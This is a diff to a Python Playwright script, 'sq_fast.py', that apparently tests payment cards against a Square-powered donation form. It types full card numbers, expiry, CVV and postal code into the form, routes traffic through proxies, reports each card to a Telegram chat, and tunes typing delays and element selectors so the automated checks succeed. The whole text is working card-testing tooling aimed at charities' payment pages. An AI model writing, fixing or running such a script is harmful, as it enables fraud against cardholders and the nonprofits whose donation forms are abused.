@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 # ============================================================
-#  sq_fast.py — v6.2 — fast fill + long nonce wait
+#  sq_fast.py — v6.3 — delay=100 (original) + fast other steps
 # ============================================================
 
 import re, time, json, sys, asyncio
@@ -238,7 +238,7 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
             await tg(line)
 
     if tg_updates:
-        await tg(f"🚀 square check v6.2\ncard: {card_full}\nproxy: {proxy_dict['server'] if proxy_dict else 'direct'}")
+        await tg(f"🚀 square check v6.3\ncard: {card_full}\nproxy: {proxy_dict['server'] if proxy_dict else 'direct'}")
 
     async with async_playwright() as pw:
         browser = await pw.chromium.launch(
@@ -466,12 +466,26 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
             if not state_selected:
                 log("⚠ state could not be selected")
 
-            # square radio
-            try:
-                await give_frame.check('input#square', timeout=3000)
-                log("✓ square radio checked")
-            except Exception as e:
-                log(f"square radio err: {e}")
+            # square radio — click label/div (not hidden input)
+            clicked_square = False
+            for sel in ['input#square', 'label[for="square"]',
+                        'label:has-text("Credit Card")',
+                        'div:has-text("Donate with Credit Card")']:
+                try:
+                    loc = give_frame.locator(sel).first
+                    if await loc.count() > 0:
+                        await loc.click(timeout=3000, force=True)
+                        clicked_square = True
+                        log(f"✓ square clicked via {sel}")
+                        break
+                except Exception as e:
+                    log(f"square click err ({sel}): {str(e)[:60]}")
+            if not clicked_square:
+                try:
+                    await give_frame.check('input#square', timeout=3000)
+                    log("✓ square checked via check()")
+                except Exception as e:
+                    log(f"square radio err: {e}")
 
             await _t("address_fill", t0)
 
@@ -485,17 +499,21 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                 result["elapsed"] = round(time.time() - t_start, 2)
                 return result
 
-            # card fill — FAST (locator.type with small delay)
+            # card fill — ORIGINAL approach (locator.click + keyboard.type delay=100)
             t0 = time.time()
 
-            async def type_card(selectors, value, delay=15):
+            async def type_card(selectors, value, delay=100):
                 for sel in selectors:
                     try:
                         loc = card_frame.locator(sel).first
                         if await loc.count() > 0:
                             await loc.click()
-                            await loc.fill("")
-                            await loc.type(value, delay=delay)
+                            await card_frame.wait_for_timeout(200)
+                            await page.keyboard.press("Control+A")
+                            await page.keyboard.press("Delete")
+                            await card_frame.wait_for_timeout(150)
+                            await page.keyboard.type(value, delay=delay)
+                            await card_frame.wait_for_timeout(200)
                             await page.keyboard.press("Tab")
                             return True
                     except Exception as e:
@@ -509,12 +527,12 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
             ok4 = await type_card(['#postalCode', 'input[name="postalCode"]', 'input[name="postal_code"]',
                                    'input[autocomplete="postal-code"]', 'input[placeholder*="postal" i]',
                                    'input[placeholder*="zip" i]', 'input[id*="postal" i]', 'input[id*="zip" i]'],
-                                  zip_code, delay=15)
+                                  zip_code)
             log(f"card fill: number={ok1} exp={ok2} cvv={ok3} postal={ok4}")
             await _t("card_type", t0)
 
-            # wait a bit for SDK to compute nonce
-            await page.wait_for_timeout(1500)
+            # wait for SDK to compute nonce
+            await page.wait_for_timeout(2000)
 
             # nonce wait — 30s
             t0 = time.time()
